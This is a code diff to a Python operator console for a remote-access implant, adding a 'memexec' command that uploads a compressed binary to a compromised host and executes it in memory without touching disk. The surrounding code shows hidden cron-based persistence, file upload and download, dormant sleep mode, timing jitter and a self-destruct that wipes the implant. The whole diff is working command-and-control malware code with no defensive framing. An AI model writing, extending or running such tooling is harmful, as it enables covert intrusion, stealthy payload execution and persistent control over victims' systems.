@@ -65,6 +65,7 @@ VERB_CMD_UPLOAD_END = ord('X')
 VERB_CMD_KILL     = ord('K')
 VERB_CMD_HELLO    = ord('H')
 VERB_CMD_ACTIVATE = ord('A')
+VERB_CMD_MEMEXEC  = ord('M')
 
 VERB_RPL_ACK  = 0x80
 VERB_RPL_DATA = 0x81
@@ -568,6 +569,34 @@ class Console:
         else:
             self.exec_cmd("rm -f /var/lib/.sysmond-remote /etc/cron.d/.sysmond-remote 2>/dev/null && echo '[persist] removed'")
 
+    def do_memexec(self, local_path: str) -> None:
+        try:
+            with open(local_path, 'rb') as f:
+                raw = f.read(OUTBUF_MAX)
+        except (OSError, IOError) as e:
+            _err(str(e)); return
+        compressed = zlib.compress(raw)
+        ratio = len(compressed) * 100 // len(raw) if raw else 100
+        _info(f"{local_path} ({len(raw)}B -> {len(compressed)}B, {ratio}%) -> memfd")
+        if not self.send_chunks(b"-"):
+            _err("Send path failed"); return
+        if not self.send_cmd(VERB_CMD_UPLOAD, struct.pack('<H', len(raw))):
+            _err("Upload start failed"); return
+        self._jitter()
+        if not self.send_chunks(compressed, label="memexec"):
+            _err("Send binary failed"); return
+        if not self.send_cmd(VERB_CMD_MEMEXEC):
+            _err("Memexec failed"); return
+        time.sleep(2)
+        output = self.recv_output()
+        if output:
+            sys.stdout.buffer.write(output)
+            if output[-1:] != b'\n':
+                sys.stdout.buffer.write(b'\n')
+            sys.stdout.buffer.flush()
+        else:
+            _ok("Executed (no output)")
+
     # ── Status line ──
 
     def _status(self) -> str:
@@ -588,8 +617,8 @@ class Console:
 
         try:
             import readline
-            CMDS = ['upload', 'download', 'sleep', 'wake', 'exit', 'quit',
-                     'help', 'sysinfo', 'selfdestruct', 'persist']
+            CMDS = ['upload', 'download', 'memexec', 'sleep', 'wake', 'exit',
+                     'quit', 'help', 'sysinfo', 'selfdestruct', 'persist']
             def _completer(text, state):
                 matches = [c + ' ' for c in CMDS if c.startswith(text)]
                 return matches[state] if state < len(matches) else None
@@ -641,6 +670,12 @@ class Console:
                     print("  Usage: download <remote_path> <local_path>")
                 else:
                     self.download(parts[1], parts[2])
+            elif cmd.startswith("memexec "):
+                parts = cmd.split(None, 1)
+                if len(parts) != 2:
+                    print("  Usage: memexec <local_binary>")
+                else:
+                    self.do_memexec(parts[1])
             elif cmd == "help":
                 print(f"  {C.B}Shell{C.R}")
                 print(f"    {C.CYN}<command>{C.R}                  Execute shell command")
@@ -648,6 +683,7 @@ class Console:
                 print(f"  {C.B}File transfer{C.R} {C.DIM}(zlib compressed){C.R}")
                 print(f"    {C.CYN}upload <local> <remote>{C.R}   Upload file to target")
                 print(f"    {C.CYN}download <remote> <local>{C.R} Download file from target")
+                print(f"    {C.CYN}memexec <local_binary>{C.R}    Execute binary in-memory (no disk)")
                 print(f"  {C.B}Control{C.R}")
                 print(f"    {C.CYN}sleep{C.R} / {C.CYN}wake{C.R}             Dormant mode toggle")
                 print(f"    {C.CYN}persist on{C.R} / {C.CYN}off{C.R}         Check/remove persistence")
@@ -687,6 +723,9 @@ def main() -> None:
     sub.add_parser("sysinfo", help="Quick system info")
     sub.add_parser("selfdestruct", help="Wipe implant")
 
+    mx = sub.add_parser("memexec", help="Execute binary in-memory")
+    mx.add_argument("binary_path")
+
     args = ap.parse_args()
 
     try:
@@ -713,6 +752,8 @@ def main() -> None:
         c.do_sysinfo()
     elif args.action == "selfdestruct":
         c.do_selfdestruct()
+    elif args.action == "memexec":
+        c.do_memexec(args.binary_path)
 
     sock.close()
 
